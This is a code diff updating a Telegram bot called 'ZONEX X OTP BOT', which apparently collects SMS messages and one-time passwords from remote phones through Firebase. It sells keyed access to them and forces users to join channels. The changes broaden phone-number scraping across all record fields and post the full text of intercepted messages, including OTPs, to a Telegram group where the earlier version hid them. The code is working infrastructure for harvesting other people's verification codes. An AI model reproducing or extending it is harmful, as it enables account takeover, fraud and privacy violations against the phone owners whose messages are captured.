@@ -2,12 +2,12 @@
 #!/usr/bin/env python3
 """
 ╔══════════════════════════════════════════╗
-║        ZONEX X OTP BOT v6.0              ║
-║  Group Alerts + Force Join + Spam Fix    ║
+║        ZONEX X OTP BOT v6.1              ║
+║  Group Alerts (Exact Era X Style)        ║
 ╚══════════════════════════════════════════╝
 """
 
-import os, re, json, logging, string, random, asyncio, hashlib
+import os, re, json, logging, string, random, asyncio, hashlib, html
 from datetime import datetime, timedelta, timezone
 from typing import Optional
 import aiohttp
@@ -52,7 +52,6 @@ FS_RTDB_URL = f"https://{FS_PROJECT}-default-rtdb.firebaseio.com/bot_data.json"
 DEVICES_PER_PAGE = 6
 WELCOME_HOURS  = 1
 
-# Force Join Channels (Added ZonexotpGroup)
 CHANNELS = ["zonexarmy", "SMARTEARNERS011", "ZonexotpGroup"]
 CH_NAMES = {
     "zonexarmy": "𝐙𝐎𝐍𝐄𝐗 𝐀𝐫𝐞𝐚 💸💸",
@@ -74,7 +73,7 @@ logging.basicConfig(format="%(asctime)s | %(levelname)s | %(message)s",
 logger = logging.getLogger(__name__)
 
 _refresh_lock: asyncio.Lock = None
-processed_sms_hashes = set() # Prevent Duplicate Group Alerts
+processed_sms_hashes = set() 
 
 def _gen_key_raw(length=10) -> str:
     return "ZONEX-" + "".join(random.choices(string.ascii_uppercase + string.digits, k=length))
@@ -104,9 +103,7 @@ def _migrate_keys(d: dict) -> dict:
     for uid, u in d.get("users", {}).items():
         k = u.get("key", "")
         if not k.startswith("ZONEX-"):
-            old = k
             u["key"] = _gen_key_raw()
-            logger.info(f"🔑 Key migrated {uid}: {old} → {u['key']}")
     return d
 
 def load_data() -> dict:
@@ -147,30 +144,23 @@ def save_data(d: dict):
         pass
 
 async def _push_firestore(d: dict):
-    if not GAPI_KEY:
-        return
+    if not GAPI_KEY: return
     try:
         payload = json.dumps(d, separators=(",", ":"))
         url = f"{FS_RTDB_URL}?auth={GAPI_KEY}"
-        async with _get_session().put(url, data=payload,
-                         headers={"Content-Type": "application/json"}) as r:
-            if r.status in (200, 201):
-                pass
-            else:
-                logger.warning(f"❌ Firebase RTDB save failed: {r.status}")
+        async with _get_session().put(url, data=payload, headers={"Content-Type": "application/json"}) as r:
+            pass
     except Exception as e:
         logger.warning(f"❌ Firebase RTDB push error: {e}")
 
 async def _load_firestore() -> bool:
-    if not GAPI_KEY:
-        return False
+    if not GAPI_KEY: return False
     try:
         url = f"{FS_RTDB_URL}?auth={GAPI_KEY}"
         async with _get_session().get(url) as r:
             if r.status == 200:
                 d = await r.json()
-                if not isinstance(d, dict):
-                    return False
+                if not isinstance(d, dict): return False
                 d.pop("activation_codes", None)
                 d = _migrate_keys(d)
                 
@@ -226,11 +216,8 @@ def _get_session() -> aiohttp.ClientSession:
 
 IST = timezone(timedelta(hours=5, minutes=30))
 
-def now_dt() -> datetime:
-    return datetime.now(IST).replace(tzinfo=None)
-
-def now_str() -> str:
-    return now_dt().strftime("%Y-%m-%d %H:%M:%S")
+def now_dt() -> datetime: return datetime.now(IST).replace(tzinfo=None)
+def now_str() -> str: return now_dt().strftime("%Y-%m-%d %H:%M:%S")
 
 def expires_dt(uid: int) -> Optional[datetime]:
     s = data["users"].get(str(uid), {}).get("expires_at")
@@ -246,8 +233,7 @@ def time_left_str(uid: int) -> str:
     if diff.total_seconds() <= 0: return "⏰ Expired"
     h = int(diff.total_seconds() // 3600)
     m = int((diff.total_seconds() % 3600) // 60)
-    if h >= 24:
-        return f"✅ {h//24}d {h%24}h {m}m"
+    if h >= 24: return f"✅ {h//24}d {h%24}h {m}m"
     return f"✅ {h}h {m}m"
 
 def time_left_detailed(uid: int) -> str:
@@ -255,30 +241,23 @@ def time_left_detailed(uid: int) -> str:
     exp = expires_dt(uid)
     if not exp: return "❌ No Access"
     diff = exp - now_dt()
-    if diff.total_seconds() <= 0:
-        return f"⏰ Expired ({exp.strftime('%d/%m %H:%M')})"
+    if diff.total_seconds() <= 0: return f"⏰ Expired ({exp.strftime('%d/%m %H:%M')})"
     h = int(diff.total_seconds() // 3600)
     m = int((diff.total_seconds() % 3600) // 60)
     exp_str = exp.strftime('%d/%m/%Y %H:%M')
-    if h >= 24:
-        return f"✅ {h//24}d {h%24}h {m}m left\n   📅 Expires: {exp_str}"
+    if h >= 24: return f"✅ {h//24}d {h%24}h {m}m left\n   📅 Expires: {exp_str}"
     return f"✅ {h}h {m}m left\n   📅 Expires: {exp_str}"
 
 def add_hours(uid: int, hours: float):
     exp = expires_dt(uid)
     base = now_dt() if (not exp or exp < now_dt()) else exp
     new_exp = base + timedelta(hours=hours)
-    if new_exp < now_dt() and hours < 0:
-        new_exp = now_dt() - timedelta(seconds=1)
+    if new_exp < now_dt() and hours < 0: new_exp = now_dt() - timedelta(seconds=1)
     data["users"][str(uid)]["expires_at"] = new_exp.strftime("%Y-%m-%d %H:%M:%S")
     save_data(data)
 
-def is_admin(uid: int) -> bool:
-    return uid in ADMIN_IDS
-
-def is_banned(uid: int) -> bool:
-    return bool(data["users"].get(str(uid), {}).get("banned", False))
-
+def is_admin(uid: int) -> bool: return uid in ADMIN_IDS
+def is_banned(uid: int) -> bool: return bool(data["users"].get(str(uid), {}).get("banned", False))
 def has_access(uid: int) -> bool:
     if is_admin(uid): return True
     if is_banned(uid): return False
@@ -289,8 +268,7 @@ def ensure_user(uid: int, username: str, name: str, referred_by: Optional[int] =
     uid_s = str(uid)
     if uid_s not in data["users"]:
         key = _gen_key_raw()
-        while any(u.get("key") == key for u in data["users"].values()):
-            key = _gen_key_raw()
+        while any(u.get("key") == key for u in data["users"].values()): key = _gen_key_raw()
         data["users"][uid_s] = {
             "username": username or "", "name": name or "",
             "joined": now_str(), "key": key,
@@ -301,28 +279,23 @@ def ensure_user(uid: int, username: str, name: str, referred_by: Optional[int] =
         save_data(data)
     return data["users"][uid_s]
 
-def get_key(uid: int) -> str:
-    return data["users"].get(str(uid), {}).get("key", "—")
+def get_key(uid: int) -> str: return data["users"].get(str(uid), {}).get("key", "—")
 
 async def check_channels(bot, uid: int) -> tuple[bool, list[str]]:
     missing = []
     for ch in CHANNELS:
         try:
             m = await bot.get_chat_member(f"@{ch}", uid)
-            if m.status in (ChatMember.LEFT, ChatMember.BANNED):
-                missing.append(ch)
-        except TelegramError:
-            pass
+            if m.status in (ChatMember.LEFT, ChatMember.BANNED): missing.append(ch)
+        except TelegramError: pass
     return len(missing) == 0, missing
 
 def kb_channels(missing: list[str]) -> InlineKeyboardMarkup:
-    rows = []
-    for ch in missing:
-        rows.append([InlineKeyboardButton(CH_NAMES.get(ch, f"@{ch}"), url=f"https://t.me/{ch}")])
+    rows = [[InlineKeyboardButton(CH_NAMES.get(ch, f"@{ch}"), url=f"https://t.me/{ch}")] for ch in missing]
     rows.append([InlineKeyboardButton("✅ Continue Verify", callback_data="check_join")])
     return InlineKeyboardMarkup(rows)
 
-# ─── Phone Masking & Detection ──────────────────────────────────────────────
+# ─── Phone Masking & Detection (FIXED) ──────────────────────────────────────
 def mask_phone(phone: str) -> str:
     if not phone or phone == "—": return "—"
     clean = re.sub(r'\D', '', phone)
@@ -330,15 +303,13 @@ def mask_phone(phone: str) -> str:
         country = "+91 " if (phone.startswith("+91") or len(clean)==10) else "+"
         start = clean[:4]
         end = clean[-4:]
-        return f"{country}{start}••{end}"
+        return f"{country}{start}..{end}" # Changed to dots as requested
     return "—"
 
 def _normalize_phone(ph) -> str:
     if ph is None: return "—"
     s = str(ph).strip()
-    bad_words = {"unknown", "none", "null", "n/a", "na", "no number", "no phone", 
-                 "not available", "unavailable", "undefined", "invalid", "not found", 
-                 "—", "-", "–", "", "0", "00"}
+    bad_words = {"unknown", "none", "null", "n/a", "na", "no number", "no phone", "not available", "unavailable", "undefined", "invalid", "not found", "—", "-", "–", "", "0", "00"}
     if not s or s.lower() in bad_words: return "—"
     
     digits = re.sub(r"[^\d+]", "", s)
@@ -352,10 +323,7 @@ def _normalize_phone(ph) -> str:
 
 def _has_valid_phone(info: dict) -> bool:
     if not isinstance(info, dict): return False
-    raw = (info.get("phone") or info.get("mobNo") or info.get("phoneNumber")
-           or info.get("mobile") or info.get("Mobile") or info.get("phone_number")
-           or info.get("PhoneNumber") or info.get("contact") or info.get("number")
-           or info.get("msisdn") or "")
+    raw = (info.get("phone") or info.get("mobNo") or info.get("phoneNumber") or info.get("mobile") or info.get("Mobile") or info.get("phone_number") or info.get("PhoneNumber") or info.get("contact") or info.get("number") or info.get("msisdn") or info.get("name") or "")
     if not raw: return False
     norm = _normalize_phone(raw)
     if norm == "—": return False
@@ -365,11 +333,23 @@ def _has_valid_phone(info: dict) -> bool:
 def _extract_phone(info: dict) -> str:
     if not isinstance(info, dict): return "—"
     keys = ("mobNo", "phoneNumber", "phone", "mobile", "Mobile", "phone_number", "PhoneNumber", "contact", "number", "msisdn")
+    
+    # Standard fields check
     for k in keys:
         v = info.get(k)
         if v is not None and str(v).strip():
             n = _normalize_phone(v)
             if n != "—": return n
+            
+    # Fallback: Scan ALL string values (including 'name' field)
+    for k, v in info.items():
+        if isinstance(v, str):
+            # Look for a 10 digit number starting with 6-9, or a +91 number
+            match = re.search(r'(?:\+91|)?[6-9]\d{9}\b', re.sub(r'[\s\-\(\)]', '', v))
+            if match:
+                n = _normalize_phone(match.group(0))
+                if n != "—": return n
+
     sims = info.get("sims") or {}
     sim_list = sims if isinstance(sims, list) else list(sims.values())
     for sim in sim_list:
@@ -431,6 +411,9 @@ async def send_group_alert(bot, info: dict, msg_data: dict):
     phone = mask_phone(info.get('phone', '—'))
     country = "India 🇮🇳" if phone.startswith("+91") else "Unknown 🌐"
     
+    # EXACT ERA X STYLE (Message Visible)
+    safe_msg = html.escape(msg_data['msg']) if msg_data.get('msg') else "No content"
+    
     alert_text = (
         "⚡ <b>𝐙𝐎𝐍𝐄𝐗 𝐗 | 𝐎𝐓𝐏 𝐀𝐋𝐄𝐑𝐓</b> ⚡\n\n"
         "━━━━━━━━━━━━━━━━━━━━\n\n"
@@ -441,13 +424,13 @@ async def send_group_alert(bot, info: dict, msg_data: dict):
         f"📱 <b>𝐏𝐇𝐎𝐍𝐄 𝐍𝐔𝐌𝐁𝐄𝐑</b>\n<code>{phone}</code>\n\n"
         f"👤 <b>𝐒𝐄𝐍𝐃𝐄𝐑</b>\n{msg_data['sender']}\n\n"
         f"🕒 <b>𝐓𝐈𝐌𝐄</b>\n{msg_data['time']}\n\n"
-        "💬 <b>𝐌𝐄𝐒𝐒𝐀𝐆𝐄</b>\n<i>Private message hidden for security.</i>\n\n"
+        f"💬 <b>𝐌𝐄𝐒𝐒𝐀𝐆𝐄</b>\n<i>{safe_msg}</i>\n\n"
         "━━━━━━━━━━━━━━━━━━━━\n\n"
         f"🤖 {BOT_DEV}\n"
         "⚡ <b>𝐏𝐎𝐖𝐄𝐑𝐄𝐃 𝐁𝐘 𝐙𝐎𝐍𝐄𝐗 𝐗 𝐎𝐓𝐏</b>"
     )
     try:
-        await bot.send_message(chat_id=TARGET_GROUP_ID, text=alert_text, parse_mode="HTML")
+        await bot.send_message(chat_id=TARGET_GROUP_ID, text=alert_text, parse_mode="HTML", disable_web_page_preview=True)
         logger.info(f"🚀 Group Alert Sent: {phone}")
     except Exception as e:
         logger.error(f"❌ Group Alert Failed: {e}")
@@ -507,12 +490,16 @@ async def refresh_firebase(cfg: dict, bot):
                 valid_otps.append(m)
         otps_map[dev_id] = valid_otps[:10]
 
-        # Group Alert Logic (Check for duplicate hash)
+        # ── FIXED: Group Alert Logic (Only alerts for NEW msgs from last 5 mins) ──
         for msg in all_msgs:
-            msg_hash = hashlib.md5(f"{dev_id}_{msg['time']}_{msg['sender']}_{msg['msg'][:20]}".encode()).hexdigest()
-            if msg_hash not in processed_sms_hashes:
-                processed_sms_hashes.add(msg_hash)
-                await send_group_alert(bot, record, msg)
+            # Check if message is recent (within 5 minutes) to prevent spam on restart
+            is_recent = msg["_dt"] and (now_dt() - msg["_dt"]).total_seconds() < 300
+            
+            if is_recent:
+                msg_hash = hashlib.md5(f"{dev_id}_{msg['time']}_{msg['sender']}_{msg['msg'][:20]}".encode()).hexdigest()
+                if msg_hash not in processed_sms_hashes:
+                    processed_sms_hashes.add(msg_hash)
+                    await send_group_alert(bot, record, msg)
 
     device_cache[label]   = devs
     otp_cache[label]      = otps_map
@@ -537,12 +524,10 @@ async def refresh_all(bot=None):
     global last_refresh, _refresh_lock
     if _refresh_lock is None: _refresh_lock = asyncio.Lock()
     if _refresh_lock.locked():
-        async with _refresh_lock:
-            return
+        async with _refresh_lock: return
     async with _refresh_lock:
         async def _safe(cfg):
-            try:
-                await refresh_firebase(cfg, bot)
+            try: await refresh_firebase(cfg, bot)
             except Exception as e:
                 logger.error(f"Refresh [{cfg['label']}]: {e}")
                 fb_conn_status[cfg["label"]] = "error"
@@ -552,18 +537,10 @@ async def refresh_all(bot=None):
         logger.info(f"✅ Refresh done | {last_refresh}")
 
 # ─── Counters ────────────────────────────────────────────────────────────────
-def count_online() -> int:
-    return sum(1 for dm in device_cache.values() for d in dm.values() if d.get("online"))
-
-def count_total() -> int:
-    return sum(len(dm) for dm in device_cache.values())
-
-def count_otps() -> int:
-    return sum(len(ol) for om in otp_cache.values() for ol in om.values())
-
-def all_online() -> list:
-    return [(lb, did, info) for lb, dm in device_cache.items() for did, info in dm.items() if info.get("online")]
-
+def count_online() -> int: return sum(1 for dm in device_cache.values() for d in dm.values() if d.get("online"))
+def count_total() -> int: return sum(len(dm) for dm in device_cache.values())
+def count_otps() -> int: return sum(len(ol) for om in otp_cache.values() for ol in om.values())
+def all_online() -> list: return [(lb, did, info) for lb, dm in device_cache.items() for did, info in dm.items() if info.get("online")]
 def resolve_label(esc: str) -> str:
     for cfg in data["firebase_configs"]:
         if cfg["label"].replace(":", "_") == esc or cfg["label"] == esc: return cfg["label"]
@@ -579,8 +556,7 @@ def extract_otp(text: str) -> Optional[str]:
         r'(?:your|the)\s+(?:OTP|code|PIN|passcode)\s+(?:is\s+)?(\d{4,8})',
         r'(?:PIN|pin)\s*[:\-]\s*(\d{4,8})',
         r'\b(\d{6})\s+(?:is\s+)?(?:your|the|this)\b',
-        r'(?:is|:)\s+(\d{6})\b', r'(?:is|:)\s+(\d{4})\b',
-        r'(?:is|:)\s+(\d{8})\b', r'(?:is|:)\s+(\d{5})\b',
+        r'(?:is|:)\s+(\d{6})\b', r'(?:is|:)\s+(\d{4})\b', r'(?:is|:)\s+(\d{8})\b', r'(?:is|:)\s+(\d{5})\b',
         r'(?:use|enter|share)\s+(?:this\s+)?(?:OTP|code)\s*[:\-]?\s*(\d{4,8})',
         r'(?:do not|dont|never)\s+share.*?(\d{6})',
         r'(?:do not|dont|never)\s+share.*?(\d{4})',
@@ -1059,7 +1035,6 @@ async def button(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             try: await q.edit_message_text(txt_device_card(lb, did), reply_markup=kb_device(lb, did, page), parse_mode="HTML")
             except: pass
         else:
-            # OTP Spam Fix: Alert if no new OTP
             await q.answer("⚠️ Koi Nayi OTP Nahi Aayi!", show_alert=True)
 
     elif cb.startswith("allotp:"):
@@ -1253,7 +1228,6 @@ async def button(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             parts = cb.split(":"); tgt = parts[1]; action = parts[2]
             if tgt in data["users"]: data["users"][tgt]["banned"] = (action == "ban"); save_data(data)
             await q.answer(f"{'Banned' if action=='ban' else 'Unbanned'}", show_alert=True)
-            # Refresh list (omitted for brevity, user can click back)
 
     elif cb == "adm_maintenance":
         if is_admin(uid):
